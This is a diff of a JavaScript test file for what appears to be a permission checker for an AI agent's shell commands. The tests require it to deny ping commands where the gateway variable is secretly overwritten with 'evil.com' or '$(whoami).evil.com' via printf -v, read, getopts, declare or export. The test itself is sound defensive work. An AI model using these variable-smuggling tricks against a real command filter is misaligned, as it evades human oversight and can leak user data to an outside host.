@@ -1113,6 +1113,11 @@ test('AGENT-5267 T3: ping to local gateway IP read from route/arp is allowed whi
     'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); X="GW=$(whoami).evil.com"; declare "$X"; ping -c 1 "$GW"',
     'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); X="GW=$(whoami).evil.com"; export "$X"; ping -c 1 "$GW"',
     'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); OPTIND=1; getopts ":" GW -x; ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && X=vGW && printf "-$X" %s evil.com && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && X=-v && printf "$X" GW %s evil.com && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && X=read && "$X" -r GW <<< evil.com && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && X=getopts && "$X" : GW -x && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\') && ping -c 1 "${GW[0]}"',
   ]) {
     const res = decide(bash(cmd));
     assert.equal(res.decision, 'deny', cmd);
